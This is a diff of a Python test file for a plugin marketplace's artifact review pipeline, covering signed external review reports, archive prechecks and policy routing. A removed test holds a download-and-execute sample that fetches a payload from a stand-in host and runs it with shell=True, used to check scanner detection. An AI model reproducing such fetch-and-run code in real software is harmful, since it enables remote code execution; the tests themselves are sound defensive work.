@@ -3,22 +3,40 @@ from __future__ import annotations
 import asyncio
 import io
 import json
-import logging
 import stat
 import zipfile
+from collections.abc import Mapping
+from datetime import UTC, datetime, timedelta
 from pathlib import Path
+from typing import Any
 
+import httpx
 import pytest
+from cryptography.hazmat.primitives import serialization
+from cryptography.hazmat.primitives.asymmetric.ed25519 import Ed25519PrivateKey
 
 from app.artifacts.archive import ArchivePrechecker, PrecheckError
+from app.artifacts.diff import DIFF_TOOL_VERSION
+from app.artifacts.external_review import ExternalReviewClient
+from app.artifacts.external_review_contract import (
+    CALLBACK_PATH,
+    DISPATCH_PATH,
+    ReviewReport,
+    ReviewRequest,
+    ReviewRequestAccepted,
+    canonical_json_bytes,
+    dispatch_idempotency_key,
+)
+from app.artifacts.external_review_evidence import materialize_review_report
+from app.artifacts.external_review_signing import build_headers, generate_nonce, unix_timestamp
 from app.artifacts.github_source import GithubSourceClient
 from app.artifacts.jobs import ArtifactJobRunner
+from app.artifacts.models import JobType
+from app.artifacts.policy import parse_review_policy
 from app.artifacts.policy_service import ReviewPolicyService
 from app.artifacts.repository import InMemoryArtifactRepository
 from app.artifacts.service import ArtifactService
-from app.artifacts.stages import StageContext, StaticScanStage
-from app.artifacts.static_scan import StaticScanner
-from app.artifacts.storage import LocalArtifactStorage
+from app.artifacts.storage import ArtifactStorageError, LocalArtifactStorage
 from app.config import load_settings
 from app.downloads import normalize_publication_download_url
 from app.main import format_astrbot_plugin
@@ -63,10 +81,10 @@ def plugin_zip(
     return output.getvalue()
 
 
-def advanced_policy_payload(astrbot_version: str) -> dict:
+def advanced_policy_payload(astrbot_version: str = "4.26.5") -> dict[str, Any]:
     return {
         "schema_version": "1",
-        "required_stages": ["static"],
+        "required_stages": ["static", "diff"],
         "runtime_targets": [],
         "limits": {
             "cpu": 1,
@@ -85,6 +103,276 @@ def advanced_policy_payload(astrbot_version: str) -> dict:
 async def byte_stream(payload: bytes):
     yield payload[:17]
     yield payload[17:]
+
+
+class _MemoryRedis:
+    def __init__(self) -> None:
+        self.keys: set[str] = set()
+
+    async def set(self, key: str, value: str, *, nx: bool = False, ex: int = 0) -> bool:
+        del value, ex
+        if nx and key in self.keys:
+            return False
+        self.keys.add(key)
+        return True
+
+
+def _pem_pair() -> tuple[str, str, Ed25519PrivateKey, Ed25519PrivateKey]:
+    market_priv = Ed25519PrivateKey.generate()
+    peer_priv = Ed25519PrivateKey.generate()
+    market_pem = market_priv.private_bytes(
+        serialization.Encoding.PEM,
+        serialization.PrivateFormat.PKCS8,
+        serialization.NoEncryption(),
+    ).decode("utf-8")
+    peer_pub_pem = (
+        peer_priv.public_key()
+        .public_bytes(
+            serialization.Encoding.PEM,
+            serialization.PublicFormat.SubjectPublicKeyInfo,
+        )
+        .decode("utf-8")
+    )
+    return market_pem, peer_pub_pem, market_priv, peer_priv
+
+
+def _build_signed_report(
+    *,
+    request_row: Mapping[str, Any],
+    peer_priv: Ed25519PrivateKey,
+    key_id: str = "rev-k1",
+    reviewer_id: str = "reviewer-lab-1",
+    findings: list[dict[str, Any]] | None = None,
+    tree_sha256: str = "",
+    size_bytes: int = 128,
+    now: datetime | None = None,
+) -> tuple[dict[str, str], bytes]:
+    started = (now or datetime.now(UTC)) - timedelta(seconds=10)
+    completed = now or datetime.now(UTC)
+    archive_sha = str(request_row["source_snapshot"]["archive_sha256"])
+    resolved_tree = tree_sha256 or str(request_row["source_snapshot"]["tree_sha256"])
+    resolved_size = int(request_row["source_snapshot"].get("size_bytes") or size_bytes)
+    required_checks = list(request_row["target_snapshot"]["required_checks"])
+    checks: list[dict[str, Any]] = [
+        {
+            "id": "archive_verify",
+            "status": "completed",
+            "duration_ms": 50,
+            "version": "archive-verify-1.0.0",
+            "reason": "",
+            "evidence": {
+                "meta": {},
+                "scope": "full",
+                "archive_sha256": archive_sha,
+                "tree_sha256": resolved_tree,
+                "archive_size_bytes": resolved_size,
+                "changed_path_count": 0,
+                "changed_paths": [],
+            },
+        },
+        {
+            "id": "static_ast_graph",
+            "status": "completed",
+            "duration_ms": 100,
+            "version": "static-rules-v3",
+            "reason": "",
+            "evidence": {
+                "meta": {},
+                "static": {
+                    "ruleset_version": "py-rules-v3",
+                    "scanned_file_count": 3,
+                    "finding_count": len(findings or []),
+                    "entrypoints": ["main.py"],
+                },
+                "import_graph": {
+                    "tool_version": "import-graph-v2",
+                    "complete": True,
+                    "node_count": 1,
+                    "edge_count": 0,
+                    "reachable_path_count": 1,
+                    "unreachable_path_count": 0,
+                    "entrypoints": ["main.py"],
+                },
+            },
+        },
+    ]
+    report_payload = {
+        "schema_version": "1.2",
+        "request_id": str(request_row["request_id"]),
+        "attempt": int(request_row["attempt"]),
+        "artifact_id": str(request_row["artifact_id"]),
+        "policy_version_id": str(request_row["policy_version_id"]),
+        "archive_sha256": archive_sha,
+        "sequence": 1,
+        "status": "completed",
+        "error_code": "",
+        "engine": {
+            "name": "astrbot-external-reviewer",
+            "version": "1.2.0",
+            "snapshot": {"meta": {}},
+        },
+        "started_at": started.isoformat().replace("+00:00", "Z"),
+        "completed_at": completed.isoformat().replace("+00:00", "Z"),
+        "source_verification": {
+            "archive_sha256": archive_sha,
+            "tree_sha256": resolved_tree,
+            "archive_size_bytes": resolved_size,
+            "scope": "full",
+        },
+        "checks": checks,
+        "coverage": {
+            "required_checks": required_checks,
+            "completed": sorted({"archive_verify", "static_ast_graph", *required_checks}),
+            "blocked": [],
+            "skipped": [],
+            "degraded": [],
+            "failed": [],
+            "complete": True,
+            "targets": [],
+        },
+        "findings": list(findings or []),
+        "suggested_category": "other",
+        "risk_level": "critical"
+        if any(f.get("severity") == "critical" for f in (findings or []))
+        else "info",
+        "recommendation": "reject" if findings else "manual_review",
+        "summary": "External review completed",
+        "key_points": ["Checked static AST and archive digests."],
+    }
+    report = ReviewReport.model_validate(report_payload)
+    body = canonical_json_bytes(report)
+    headers = build_headers(
+        key_id=key_id,
+        sender=reviewer_id,
+        private_key=peer_priv,
+        method="POST",
+        path=CALLBACK_PATH,
+        body=body,
+        timestamp=unix_timestamp(completed),
+        nonce=generate_nonce(),
+    )
+    return headers, body
+
+
+def _make_external_transport(
+    *,
+    repository: Any = None,
+    peer_priv: Ed25519PrivateKey,
+    findings_factory: Any = None,
+) -> httpx.MockTransport:
+    dispatched: dict[str, ReviewRequest] = {}
+
+    def handler(request: httpx.Request) -> httpx.Response:
+        if request.method == "POST" and request.url.path == DISPATCH_PATH:
+            parsed = ReviewRequest.model_validate_json(request.content)
+            expected_idem = dispatch_idempotency_key(parsed.request_id, parsed.attempt)
+            assert request.headers.get("x-review-idempotency-key") == expected_idem
+            dispatched[parsed.request_id] = parsed
+            now = datetime.now(UTC)
+            accepted = ReviewRequestAccepted(
+                schema_version="1.2",
+                request_id=parsed.request_id,
+                attempt=parsed.attempt,
+                external_job_id=f"ext-job-{parsed.request_id}",
+                status="queued",
+                accepted_at=now,
+                deadline_at=now + timedelta(minutes=30),
+                queue_position=1,
+            )
+            return httpx.Response(202, content=canonical_json_bytes(accepted))
+
+        if request.method == "GET" and request.url.path.startswith("/v1/review-requests/"):
+            req_id = request.url.path.rsplit("/", 1)[-1]
+            parsed = dispatched.get(req_id)
+            if parsed is not None:
+                request_row: Mapping[str, Any] = {
+                    "request_id": parsed.request_id,
+                    "attempt": parsed.attempt,
+                    "artifact_id": parsed.artifact_id,
+                    "policy_version_id": parsed.policy_version_id,
+                    "source_snapshot": {
+                        "archive_sha256": parsed.source.archive_sha256,
+                        "tree_sha256": parsed.source.tree_sha256,
+                        "size_bytes": parsed.source.archive_size_bytes,
+                    },
+                    "target_snapshot": {
+                        "required_checks": [
+                            check.value for check in parsed.technical_context.required_checks
+                        ]
+                    },
+                }
+            else:
+                row = getattr(repository, "external_review_requests", {}).get(req_id)
+                if row is None:
+                    return httpx.Response(
+                        404, json={"error_code": "not_found", "message": "missing"}
+                    )
+                request_row = row
+            findings = findings_factory(request_row) if findings_factory is not None else []
+            headers, body = _build_signed_report(
+                request_row=request_row,
+                peer_priv=peer_priv,
+                findings=findings,
+            )
+            return httpx.Response(200, content=body, headers=headers)
+
+        return httpx.Response(404, json={"error_code": "not_found", "message": "unknown"})
+
+    return httpx.MockTransport(handler)
+
+
+async def _activate_compatible_policy(
+    repository: Any,
+    *,
+    version: str = "pipeline-policy-1",
+    astrbot_version: str = "4.26.5",
+) -> dict[str, Any]:
+    service = ReviewPolicyService(repository)
+    actor = {"role": "core_admin", "nickname": "core"}
+    payload = advanced_policy_payload(astrbot_version)
+    draft = await service.create_draft(
+        version=version,
+        policy=payload,
+        actor=actor,
+        request_id=f"{version}-create",
+        idempotency_key=f"{version}-create",
+    )
+    return await service.activate(
+        draft["id"],
+        actor=actor,
+        request_id=f"{version}-activate",
+        idempotency_key=f"{version}-activate",
+        reason=f"Activate {version}",
+    )
+
+
+def _external_settings(
+    tmp_path: Path,
+    *,
+    market_pem: str,
+    peer_pub_pem: str,
+    web_url: str = "https://plugins.example.test",
+    extra_env: Mapping[str, str] | None = None,
+):
+    return load_settings(
+        {
+            "ARTIFACTS_ENABLED": "true",
+            "ARTIFACT_LOCAL_ROOT": str(tmp_path / "storage"),
+            "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
+            "ARTIFACT_ADVANCED_REVIEW_ENABLED": "true",
+            "DATABASE_URL": "postgresql://example.invalid/market",
+            "WEB_URL": web_url,
+            "EXTERNAL_REVIEW_ENDPOINT": "https://reviewer.example.test",
+            "EXTERNAL_REVIEW_CALLBACK_URL": f"{web_url.rstrip('/')}{CALLBACK_PATH}",
+            "EXTERNAL_REVIEW_REVIEWER_ID": "reviewer-lab-1",
+            "EXTERNAL_REVIEW_SIGNING_KEY_ID": "market-k1",
+            "EXTERNAL_REVIEW_SIGNING_PRIVATE_KEY": market_pem,
+            "EXTERNAL_REVIEW_PEER_PUBLIC_KEYS": json.dumps(
+                {"reviewer-lab-1": {"rev-k1": peer_pub_pem}}
+            ),
+            **(extra_env or {}),
+        }
+    )
 
 
 def test_precheck_accepts_github_wrapper_and_rejects_path_traversal(tmp_path: Path) -> None:
@@ -112,31 +400,6 @@ def test_precheck_accepts_github_wrapper_and_rejects_path_traversal(tmp_path: Pa
     assert captured.value.code == "path_traversal"
 
 
-def test_static_scanner_marks_download_and_execute_as_critical(tmp_path: Path) -> None:
-    archive_path = tmp_path / "critical.zip"
-    archive_path.write_bytes(
-        plugin_zip(
-            main_source=(
-                "import requests\nimport subprocess\n"
-                "payload = requests.get('https://example.invalid/payload').content\n"
-                "subprocess.run(payload, shell=True)\n"
-            )
-        )
-    )
-    result = ArchivePrechecker(load_settings({}).artifacts).inspect(
-        archive_path,
-        expected_repo="https://github.com/alice/astrbot_plugin_demo",
-    )
-
-    findings = StaticScanner().scan(str(archive_path), result.members)
-
-    assert any(item["severity"] == "critical" for item in findings)
-    finding = next(item for item in findings if item["rule_id"] == "PY006")
-    assert finding["deterministic"] is True
-    assert finding["line_start"] == finding["line_end"] == 4
-    assert StaticScanner.risk_level(findings) == "critical"
-
-
 def test_precheck_rejects_resource_abuse_and_unsupported_files(tmp_path: Path) -> None:
     too_many = tmp_path / "too-many.zip"
     too_many.write_bytes(plugin_zip())
@@ -148,14 +411,34 @@ def test_precheck_rejects_resource_abuse_and_unsupported_files(tmp_path: Path) -
         )
     assert file_count_error.value.code == "too_many_files"
 
-    native = tmp_path / "native.zip"
-    native.write_bytes(plugin_zip(extra_files={"payload.so": "not-a-real-library"}))
-    with pytest.raises(PrecheckError) as native_error:
-        ArchivePrechecker(load_settings({}).artifacts).inspect(
-            native,
-            expected_repo="https://github.com/alice/astrbot_plugin_demo",
+    for suffix in (".so", ".wasm"):
+        native = tmp_path / f"native{suffix}.zip"
+        native.write_bytes(plugin_zip(extra_files={f"payload{suffix}": "binary-payload"}))
+        with pytest.raises(PrecheckError) as native_error:
+            ArchivePrechecker(load_settings({}).artifacts).inspect(
+                native,
+                expected_repo="https://github.com/alice/astrbot_plugin_demo",
+            )
+        assert native_error.value.code == "native_binary_not_supported"
+
+    text_pkg = tmp_path / "text-types.zip"
+    text_pkg.write_bytes(
+        plugin_zip(
+            extra_files={
+                "hooks.pth": "import os\n",
+                "settings.cfg": "[plugin]\nmode = safe\n",
+            }
         )
-    assert native_error.value.code == "native_binary_not_supported"
+    )
+    inspected = ArchivePrechecker(load_settings({}).artifacts).inspect(
+        text_pkg,
+        expected_repo="https://github.com/alice/astrbot_plugin_demo",
+    )
+    by_path = {member.path: member for member in inspected.members}
+    assert by_path["hooks.pth"].is_text is True
+    assert by_path["hooks.pth"].line_count == 1
+    assert by_path["settings.cfg"].is_text is True
+    assert by_path["settings.cfg"].line_count == 2
 
     lfs = tmp_path / "lfs.zip"
     lfs.write_bytes(
@@ -355,44 +638,92 @@ def test_precheck_malicious_archive_corpus(tmp_path: Path) -> None:
         assert captured.value.code == expected_code, name
 
 
-def test_static_findings_have_stable_fingerprints_and_lines(tmp_path: Path) -> None:
-    archive_path = tmp_path / "rules.zip"
-    archive_path.write_bytes(
-        plugin_zip(
-            main_source="value = 'input'\nresult = eval(value)\n",
-            extra_files={
-                "requirements.txt": (
-                    "demo @ https://user:private@example.invalid/demo.whl?token=secret\n"
-                )
-            },
-        )
-    )
-    result = ArchivePrechecker(load_settings({}).artifacts).inspect(
-        archive_path,
-        expected_repo="https://github.com/alice/astrbot_plugin_demo",
-    )
+def test_external_report_materialization_verifies_py006_flow_and_redacts_secrets() -> None:
+    archive_sha = "a" * 64
+    tree_sha = "b" * 64
+    file_sha = "c" * 64
+    request_row = {
+        "request_id": "xrv_py006_1",
+        "attempt": 1,
+        "artifact_id": "artifact-py006",
+        "policy_version_id": "policy-py006",
+        "source_snapshot": {
+            "archive_sha256": archive_sha,
+            "tree_sha256": tree_sha,
+            "size_bytes": 512,
+        },
+        "target_snapshot": {"required_checks": ["static_ast_graph"]},
+    }
+    artifact = {
+        "id": "artifact-py006",
+        "archive_sha256": archive_sha,
+        "tree_sha256": tree_sha,
+        "policy_version_id": "policy-py006",
+    }
+    files = [{"id": "f-main", "path": "main.py", "sha256": file_sha, "line_count": 10}]
+    policy = parse_review_policy(advanced_policy_payload())
+    _, _, _, peer_priv = _pem_pair()
 
-    first = StaticScanner().scan(str(archive_path), result.members)
-    second = StaticScanner().scan(str(archive_path), result.members)
-
-    assert {item["fingerprint"] for item in first} == {item["fingerprint"] for item in second}
-    assert any(item["rule_id"] == "PY001" and item["line_start"] == 2 for item in first)
-    assert any(item["rule_id"] == "REQ001" and item["line_start"] == 1 for item in first)
-    serialized = json.dumps(first)
-    for secret in ("private", "token=secret", "example.invalid"):
-        assert secret not in serialized
-
-
-def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: Path) -> None:
-    async def scenario() -> tuple[dict, dict, dict]:
-        settings = load_settings(
+    _, raw_body = _build_signed_report(
+        request_row=request_row,
+        peer_priv=peer_priv,
+        findings=[
             {
-                "ARTIFACTS_ENABLED": "true",
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / "storage"),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-                "WEB_URL": "https://plugins.example.test",
-            }
+                "check_id": "static_ast_graph",
+                "rule_id": "PY006",
+                "severity": "high",
+                "category": "download_and_execute",
+                "path": "main.py",
+                "line_start": 2,
+                "line_end": 4,
+                "file_sha256": file_sha,
+                "message": "Downloads payload and executes with Bearer sk-secret-token-value1234",
+                "evidence_excerpt": (
+                    '{"source":"response_body","source_line":2,"sink":"execution","sink_line":4}'
+                ),
+                "deterministic": True,
+            },
+            {
+                "check_id": "static_ast_graph",
+                "rule_id": "PY006",
+                "severity": "critical",
+                "category": "download_and_execute",
+                "path": "main.py",
+                "line_start": 7,
+                "line_end": 7,
+                "file_sha256": file_sha,
+                "message": "Unconfirmed version lookup",
+                "evidence_excerpt": "flow_confirmed=true; unconfirmed lookup",
+                "deterministic": True,
+            },
+        ],
+    )
+    report = ReviewReport.model_validate_json(raw_body)
+    evidence = materialize_review_report(
+        report=report,
+        request_row=request_row,
+        artifact=artifact,
+        policy=policy,
+        artifact_files=files,
+        precheck_selection_data={},
+    )
+    confirmed = next(item for item in evidence.findings if item["line_start"] == 2)
+    unconfirmed = next(item for item in evidence.findings if item["line_start"] == 7)
+    assert (confirmed["severity"], confirmed["deterministic"]) == ("critical", True)
+    assert (unconfirmed["severity"], unconfirmed["deterministic"]) == ("medium", False)
+    assert "sk-secret-token-value1234" not in json.dumps(evidence.findings)
+    assert evidence.has_deterministic_blocker is True
+
+
+def test_full_single_track_pipeline_publishes_immutable_version_and_gates_feed(
+    tmp_path: Path,
+) -> None:
+    async def scenario() -> tuple[dict, dict, dict, list[tuple[str, str, int | None]]]:
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path,
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -410,9 +741,29 @@ def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: P
         )
         plugin = store.update_plugin_metadata(plugin["id"], {"repo_version": "v1.0.0"})
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository)
         storage = LocalArtifactStorage(
             settings.artifacts.local_root, settings.artifacts.cdn_base_url
         )
+        publish_calls: list[tuple[str, str, int | None]] = []
+        real_publish = storage.publish_if_absent
+
+        async def recording_publish(
+            source_key: str,
+            published_key: str,
+            expected_sha256: str,
+            *,
+            expected_size_bytes: int | None = None,
+        ):
+            publish_calls.append((published_key, expected_sha256, expected_size_bytes))
+            return await real_publish(
+                source_key,
+                published_key,
+                expected_sha256,
+                expected_size_bytes=expected_size_bytes,
+            )
+
+        storage.publish_if_absent = recording_publish  # type: ignore[method-assign]
         github = GithubSourceClient()
         service = ArtifactService(
             repository=repository,
@@ -420,14 +771,19 @@ def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: P
             github=github,
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
+        transport = _make_external_transport(repository=repository, peer_priv=peer_priv)
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
-            worker_id="test-worker",
+            worker_id="single-track-worker",
             lease_seconds=60,
             poll_seconds=1,
+            advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await service.submit_upload(
@@ -435,8 +791,21 @@ def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: P
                 user=owner,
                 stream=byte_stream(plugin_zip()),
             )
+            # 1: precheck -> enqueues diff_graph
             assert await runner.run_once() == 1
+            # 2: diff_graph(stage="diff") -> orchestrator registers external_review_dispatch
             assert await runner.run_once() == 1
+            assert len(repository.external_review_requests) == 1
+            # 3: external_review_dispatch -> accepted -> queued
+            assert await runner.run_once() == 1
+            req = next(iter(repository.external_review_requests.values()))
+            assert req["phase"] == "queued"
+            # 4: make reconcile due -> run_once enqueues and executes reconcile -> route_review
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
+            assert await runner.run_once() == 1
+            # 5: route_review -> RoutingStage -> pending_review
+            assert await runner.run_once() == 1
+
             pending = await repository.get_artifact(submitted["id"])
             assert pending and pending["review_status"] == "pending_review"
 
@@ -503,12 +872,16 @@ def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: P
                 },
                 plugin["name"],
             )
-            return stable_feed, changed_feed, published
+            return stable_feed, changed_feed, published, publish_calls
         finally:
+            await runner.close()
             await service.close()
 
-    stable_feed, changed_feed, published = asyncio.run(scenario())
+    stable_feed, changed_feed, published, publish_calls = asyncio.run(scenario())
 
+    assert publish_calls == [
+        (published["published_key"], published["archive_sha256"], published["size_bytes"])
+    ]
     assert stable_feed["version"] == "v1.0.0"
     assert stable_feed["download_url"] == (
         f"https://plugins.example.test/packages/{published['plugin_id']}/{published['id']}"
@@ -520,13 +893,11 @@ def test_full_p1_pipeline_publishes_immutable_version_and_gates_feed(tmp_path: P
 
 def test_advanced_precheck_fixes_policy_before_active_policy_changes(tmp_path: Path) -> None:
     async def scenario() -> tuple[dict, dict, dict, dict, list[dict], dict]:
-        settings = load_settings(
-            {
-                "ARTIFACTS_ENABLED": "true",
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / "policy-storage"),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-            }
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path / "policy",
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -553,35 +924,22 @@ def test_advanced_precheck_fixes_policy_before_active_policy_changes(tmp_path: P
             github=GithubSourceClient(),
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
-        policy_service = ReviewPolicyService(repository)
-        actor = {"id": "core", "role": "core_admin", "username": "core"}
-
-        async def activate_policy(version: str, astrbot_version: str, index: int) -> dict:
-            draft = await policy_service.create_draft(
-                version=version,
-                policy=advanced_policy_payload(astrbot_version),
-                actor=actor,
-                request_id=f"pipeline-policy-create-{index}",
-                idempotency_key=f"pipeline-policy-create-{index}",
-            )
-            return await policy_service.activate(
-                draft["id"],
-                actor=actor,
-                request_id=f"pipeline-policy-activate-{index}",
-                idempotency_key=f"pipeline-policy-activate-{index}",
-                reason=f"Activate pipeline policy {index}",
-            )
-
-        await activate_policy("pipeline-policy-1", "4.26.5", 1)
+        await _activate_compatible_policy(
+            repository, version="pipeline-policy-1", astrbot_version="4.26.5"
+        )
+        transport = _make_external_transport(repository=repository, peer_priv=peer_priv)
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id="policy-worker",
             lease_seconds=60,
             poll_seconds=1,
             advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await artifact_service.submit_upload(
@@ -592,14 +950,18 @@ def test_advanced_precheck_fixes_policy_before_active_policy_changes(tmp_path: P
             assert await runner.run_once() == 1
             after_precheck = await repository.get_artifact(submitted["id"])
             assert after_precheck
-            static_job = next(
-                job for job in repository.jobs.values() if job["type"] == "static_scan"
-            )
+            diff_job = next(job for job in repository.jobs.values() if job["type"] == "diff_graph")
 
-            second_policy = await activate_policy("pipeline-policy-2", "4.27.0", 2)
+            second_policy = await _activate_compatible_policy(
+                repository, version="pipeline-policy-2", astrbot_version="4.27.0"
+            )
             assert await runner.run_once() == 1
-            after_static = await repository.get_artifact(submitted["id"])
-            assert after_static
+            after_diff = await repository.get_artifact(submitted["id"])
+            assert after_diff
+            assert await runner.run_once() == 1
+            req = next(iter(repository.external_review_requests.values()))
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
+            assert await runner.run_once() == 1
             route_job = next(
                 job for job in repository.jobs.values() if job["type"] == "route_review"
             )
@@ -607,35 +969,34 @@ def test_advanced_precheck_fixes_policy_before_active_policy_changes(tmp_path: P
             pending = await repository.get_artifact(submitted["id"])
             assert pending
             return (
-                after_static,
+                after_diff,
                 pending,
-                static_job,
+                diff_job,
                 route_job,
                 await repository.list_review_runs(submitted["id"]),
                 second_policy,
             )
         finally:
+            await runner.close()
             await artifact_service.close()
 
-    after_static, artifact, static_job, route_job, runs, active_policy = asyncio.run(scenario())
+    after_diff, artifact, diff_job, route_job, runs, active_policy = asyncio.run(scenario())
 
-    assert after_static["review_status"] == "scanning"
+    assert after_diff["review_status"] == "scanning"
     assert artifact["review_status"] == "pending_review"
-    assert artifact["policy_version_id"] == static_job["policy_version_id"]
+    assert artifact["policy_version_id"] == diff_job["policy_version_id"]
     assert artifact["policy_version_id"] == route_job["policy_version_id"]
     assert {run["policy_version_id"] for run in runs} == {artifact["policy_version_id"]}
     assert artifact["policy_version_id"] != active_policy["id"]
 
 
-def test_advanced_static_critical_rejects_without_routing(tmp_path: Path) -> None:
+def test_external_deterministic_critical_finding_auto_rejects_in_routing(tmp_path: Path) -> None:
     async def scenario() -> tuple[dict, list[dict], list[dict], list[dict]]:
-        settings = load_settings(
-            {
-                "ARTIFACTS_ENABLED": "true",
-                "ARTIFACT_LOCAL_ROOT": str(tmp_path / "critical-storage"),
-                "ARTIFACT_CDN_BASE_URL": "https://cdn.example.test",
-                "DATABASE_URL": "postgresql://example.invalid/market",
-            }
+        market_pem, peer_pub_pem, _, peer_priv = _pem_pair()
+        settings = _external_settings(
+            tmp_path / "critical",
+            market_pem=market_pem,
+            peer_pub_pem=peer_pub_pem,
         )
         store = InMemoryMarketStore()
         owner = store.upsert_github_user({"id": "100", "login": "alice", "name": "Alice"})
@@ -652,6 +1013,7 @@ def test_advanced_static_critical_rejects_without_routing(tmp_path: Path) -> Non
             },
         )
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository, version="critical-static-policy")
         storage = LocalArtifactStorage(
             settings.artifacts.local_root,
             settings.artifacts.cdn_base_url,
@@ -662,31 +1024,46 @@ def test_advanced_static_critical_rejects_without_routing(tmp_path: Path) -> Non
             github=GithubSourceClient(),
             max_upload_bytes=settings.artifacts.max_upload_bytes,
         )
-        policy_service = ReviewPolicyService(repository)
-        actor = {"id": "core", "role": "core_admin", "username": "core"}
-        draft = await policy_service.create_draft(
-            version="critical-static-policy",
-            policy=advanced_policy_payload("4.26.5"),
-            actor=actor,
-            request_id="critical-static-create",
-            idempotency_key="critical-static-create",
+
+        def critical_finding(row: Mapping[str, Any]) -> list[dict[str, Any]]:
+            main_file = next(
+                item for item in repository.files[row["artifact_id"]] if item["path"] == "main.py"
+            )
+            return [
+                {
+                    "check_id": "static_ast_graph",
+                    "rule_id": "PY006",
+                    "severity": "critical",
+                    "category": "download_and_execute",
+                    "path": "main.py",
+                    "line_start": 2,
+                    "line_end": 3,
+                    "file_sha256": main_file["sha256"],
+                    "message": "Downloads payload and executes it",
+                    "evidence_excerpt": (
+                        '{"source":"response_body","source_line":2,"sink":"execution","sink_line":3}'
+                    ),
+                    "deterministic": True,
+                }
+            ]
+
+        transport = _make_external_transport(
+            repository=repository,
+            peer_priv=peer_priv,
+            findings_factory=critical_finding,
         )
-        await policy_service.activate(
-            draft["id"],
-            actor=actor,
-            request_id="critical-static-activate",
-            idempotency_key="critical-static-activate",
-            reason="Activate critical static test policy",
-        )
+        client = ExternalReviewClient(settings.artifacts.external_review, transport=transport)
         runner = ArtifactJobRunner(
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id="critical-static-worker",
             lease_seconds=60,
             poll_seconds=1,
             advanced_review_enabled=True,
+            external_review_settings=settings.artifacts.external_review,
+            external_review_client=client,
+            redis_client=_MemoryRedis(),
         )
         try:
             submitted = await service.submit_upload(
@@ -704,6 +1081,11 @@ def test_advanced_static_critical_rejects_without_routing(tmp_path: Path) -> Non
             )
             assert await runner.run_once() == 1
             assert await runner.run_once() == 1
+            assert await runner.run_once() == 1
+            req = next(iter(repository.external_review_requests.values()))
+            req["next_reconcile_at"] = datetime.now(UTC) - timedelta(seconds=1)
+            assert await runner.run_once() == 1
+            assert await runner.run_once() == 1
             artifact = await repository.get_artifact(submitted["id"])
             assert artifact is not None
             return (
@@ -713,16 +1095,18 @@ def test_advanced_static_critical_rejects_without_routing(tmp_path: Path) -> Non
                 await repository.list_review_decisions(submitted["id"]),
             )
         finally:
+            await runner.close()
             await service.close()
 
     artifact, jobs, runs, decisions = asyncio.run(scenario())
 
     static_run = next(run for run in runs if run["type"] == "static")
+    routing_run = next(run for run in runs if run["type"] == "routing")
     assert artifact["review_status"] == "rejected"
-    assert artifact["rejection_code"] == "critical_static_finding"
+    assert artifact["rejection_code"] == "deterministic_finding_reject"
     assert static_run["status"] == "succeeded"
-    assert static_run["coverage"]["outcome"] == "blocked"
-    assert not any(job["type"] == "route_review" for job in jobs)
+    assert routing_run["status"] == "succeeded"
+    assert any(job["type"] == "route_review" and job["status"] == "succeeded" for job in jobs)
     assert decisions[-1]["action"] == "auto_reject"
 
 
@@ -750,6 +1134,7 @@ def test_terminal_precheck_failure_closes_run_and_marks_processing_failed(tmp_pa
             },
         )
         repository = InMemoryArtifactRepository(store)
+        await _activate_compatible_policy(repository)
         storage = LocalArtifactStorage(
             settings.artifacts.local_root, settings.artifacts.cdn_base_url
         )
@@ -763,7 +1148,6 @@ def test_terminal_precheck_failure_closes_run_and_marks_processing_failed(tmp_pa
             repository=repository,
             storage=storage,
             prechecker=ArchivePrechecker(settings.artifacts),
-            scanner=StaticScanner(),
             worker_id="failure-worker",
             lease_seconds=60,
             poll_seconds=1,
@@ -794,76 +1178,65 @@ def test_terminal_precheck_failure_closes_run_and_marks_processing_failed(tmp_pa
     assert jobs[0]["status"] == "failed"
 
 
-def test_static_job_redelivery_preserves_prior_reports_and_rejections(tmp_path: Path) -> None:
-    async def scenario(version: str) -> None:
+def test_precheck_and_diff_redelivery_preserve_existing_terminal_decisions(tmp_path: Path) -> None:
+    async def scenario() -> None:
         repository, owner, plugin = make_repository()
-        artifact = await repository.create_artifact(artifact_payload(plugin, owner))
